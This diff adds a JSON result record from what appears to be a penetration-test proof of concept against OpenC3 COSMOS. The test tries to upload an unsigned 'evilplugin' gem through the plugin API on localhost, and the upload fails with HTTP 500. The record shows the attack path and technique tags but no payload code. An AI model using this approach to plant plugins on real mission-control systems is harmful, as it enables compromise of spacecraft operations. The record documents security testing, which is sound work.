@@ -1,0 +1,62 @@
+{
+  "poc_id": "POC-08",
+  "finding_id": "C-07",
+  "name": "Malicious Plugin Install (no signature check)",
+  "mitre": [
+    "T1195.002",
+    "T1505",
+    "T1543"
+  ],
+  "sparta": [
+    "PER-0002.01",
+    "EX-0012.01"
+  ],
+  "started": "2026-04-23T10:21:59.811130",
+  "mode": "api",
+  "steps": [],
+  "success": false,
+  "gem_path": "poc_results/openc3-cosmos-evilplugin-6.6.6.gem",
+  "gem_sha256": "c7a24891098ca18145434e729d1bd56119cc7db2a0ca3f00814ee188073764de",
+  "existing_plugins": [
+    "openc3-cosmos-cfs-1.0.0.gem__0",
+    "openc3-cosmos-demo-7.0.0.gem__0",
+    "openc3-cosmos-tool-admin-7.0.0.gem__0",
+    "openc3-cosmos-tool-bucketexplorer-7.0.0.gem__0",
+    "openc3-cosmos-tool-cmdsender-7.0.0.gem__0",
+    "openc3-cosmos-tool-cmdtlmserver-7.0.0.gem__0",
+    "openc3-cosmos-tool-dataextractor-7.0.0.gem__0",
+    "openc3-cosmos-tool-dataviewer-7.0.0.gem__0",
+    "openc3-cosmos-tool-docs-7.0.0.gem__0",
+    "openc3-cosmos-tool-handbooks-7.0.0.gem__0",
+    "openc3-cosmos-tool-iframe-7.0.0.gem__0",
+    "openc3-cosmos-tool-limitsmonitor-7.0.0.gem__0",
+    "openc3-cosmos-tool-packetviewer-7.0.0.gem__0",
+    "openc3-cosmos-tool-scriptrunner-7.0.0.gem__0",
+    "openc3-cosmos-tool-tablemanager-7.0.0.gem__0",
+    "openc3-cosmos-tool-tlmgrapher-7.0.0.gem__0",
+    "openc3-cosmos-tool-tlmviewer-7.0.0.gem__0",
+    "openc3-tool-base-7.0.0.gem__0"
+  ],
+  "upload_response_code": 500,
+  "upload_response_body": "{\"status\":\"error\",\"message\":\"(\\u003cunknown\\u003e): mapping values are not allowed in this context at line 1 column 12\"}",
+  "api_install_ok": false,
+  "log": [
+    "[2026-04-23 10:21:59.811] ================================================================",
+    "[2026-04-23 10:21:59.811] POC-08 (C-07) — OpenC3 plugin signature verification bypass",
+    "[2026-04-23 10:21:59.811] ================================================================",
+    "[2026-04-23 10:21:59.811] [*] Building malicious gem in-memory...",
+    "[2026-04-23 10:21:59.812] [+] Built gem: poc_results/openc3-cosmos-evilplugin-6.6.6.gem (10240 bytes)",
+    "[2026-04-23 10:21:59.812]     metadata.gz sha256 = 10be3bf922199a7d7b1ace2a452b12ee5a8cb35ed3549f93537c21d04e3906c6",
+    "[2026-04-23 10:21:59.812]     data.tar.gz sha256 = 6604008e68d0f2105c75d4f929ed3d8c2966a3b18be660b32cd87053b8608d9a",
+    "[2026-04-23 10:21:59.812] \n[STEP A1] Probing plugin API at http://127.0.0.1:2900",
+    "[2026-04-23 10:21:59.815] [+] GET /openc3-api/plugins -> HTTP 200 (775 bytes)",
+    "[2026-04-23 10:21:59.815]     existing plugins: ['openc3-cosmos-cfs-1.0.0.gem__0', 'openc3-cosmos-demo-7.0.0.gem__0', 'openc3-cosmos-tool-admin-7.0.0.gem__0', 'openc3-cosmos-tool-bucketexplorer-7.0.0.gem__0', 'openc3-cosmos-tool-cmdsender-7.0.0.gem__0']...",
+    "[2026-04-23 10:21:59.815] \n[STEP A2] Uploading openc3-cosmos-evilplugin-6.6.6.gem...",
+    "[2026-04-23 10:21:59.850] [+] POST /openc3-api/plugins -> HTTP 500",
+    "[2026-04-23 10:21:59.850]     response: {\"status\":\"error\",\"message\":\"(\\u003cunknown\\u003e): mapping values are not allowed in this context at line 1 column 12\"}",
+    "[2026-04-23 10:21:59.850] [!] upload rejected — may need a second install call",
+    "[2026-04-23 10:21:59.850] \n================================================================",
+    "[2026-04-23 10:21:59.850] [RESULT] success=False",
+    "[2026-04-23 10:21:59.850] ================================================================"
+  ]
+}
